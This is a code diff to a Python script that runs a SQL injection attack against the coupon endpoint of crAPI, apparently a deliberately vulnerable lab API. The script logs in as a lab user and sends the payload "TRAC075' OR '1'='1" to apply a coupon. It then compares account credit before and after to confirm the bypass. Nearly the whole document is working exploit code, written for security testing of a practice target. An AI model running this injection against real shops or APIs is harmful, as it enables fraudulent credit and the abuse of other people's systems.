@@ -17,12 +17,25 @@ def login(base_url: str, email: str, password: str, timeout: float = 15) -> Opti
     except:
         return None
 
-def apply_coupon_injection(base_url: str, token: str, coupon_code: str, order_id: int, timeout: float = 15) -> Optional[Dict[str, Any]]:
-    headers = {"Authorization": f"Bearer {token}"}
-    payload = {"coupon_code": coupon_code, "order_id": order_id}
+def get_credit(base_url: str, token: str, timeout: float = 15) -> Optional[float]:
     try:
-        return requests.post(f"{base_url.rstrip('/')}/workshop/api/shop/apply_coupon",
-                            json=payload, headers=headers, timeout=timeout).json()
+        r = requests.get(f"{base_url.rstrip('/')}/identity/api/v2/user/dashboard",
+                        headers={"Authorization": f"Bearer {token}"}, timeout=timeout)
+        d = r.json()
+        for k in ("available_credit", "balance", "credit"):
+            if k in d:
+                return d[k]
+        return None
+    except:
+        return None
+
+def apply_coupon_injection(base_url: str, token: str, coupon_code: str, amount: int = 75, timeout: float = 15) -> Optional[Dict[str, Any]]:
+    headers = {"Authorization": f"Bearer {token}", "Content-Type": "application/json"}
+    payload = {"coupon_code": coupon_code, "amount": amount}
+    try:
+        r = requests.post(f"{base_url.rstrip('/')}/workshop/api/shop/apply_coupon",
+                          json=payload, headers=headers, timeout=timeout)
+        return {"_status": r.status_code, **r.json()}
     except:
         return None
 
@@ -31,7 +44,7 @@ def main():
     parser.add_argument("--config", default="../crapi_config.yaml")
     parser.add_argument("--user-email", default="mike1@my.lab")
     parser.add_argument("--coupon-code", default="TRAC075")
-    parser.add_argument("--order-id", type=int, default=1)
+    parser.add_argument("--amount", type=int, default=75)
     args = parser.parse_args()
 
     cfg = load_config(Path(args.config))
@@ -49,14 +62,26 @@ def main():
     sql_payload = f"{args.coupon_code}' OR '1'='1"
     print(f"[!] Payload: {sql_payload}")
 
-    response = apply_coupon_injection(base_url, token, sql_payload, args.order_id)
+    credit_before = get_credit(base_url, token)
+    response = apply_coupon_injection(base_url, token, sql_payload, args.amount)
     if response:
-        if "error" not in response.get("message", "").lower():
+        credit_after = get_credit(base_url, token)
+        msg = response.get("message", "")
+        applied = "credit" in response and credit_before is not None and credit_after is not None and credit_after > credit_before
+        if applied:
             print(f"[+] SUCCESS! Coupon applied via SQL injection")
+            print(f"[+] Credit: {credit_before} -> {credit_after}")
             print(f"[+] Response: {response}")
-            print(f"[!] VULNERABLE: SQL Injection allows bypassing coupon claim checks")
+            print(f"[!] VULNERABLE: SQL Injection allows bypassing coupon validation")
         else:
-            print(f"[*] Response: {response}")
+            print(f"[*] HTTP {response.get('_status')} Response: {msg or response}")
+            if "already claimed" in msg.lower():
+                print(f"[*] The SQLi matched the coupon (bypassed exact-code check), but the")
+                print(f"[*] 'already claimed' guard blocked re-application in this lab version.")
+            elif "not found" in msg.lower():
+                print(f"[*] Coupon not found for this injection payload.")
+            else:
+                print(f"[*] Coupon was not applied (no credit change).")
     else:
         print("[!] Request failed")
 
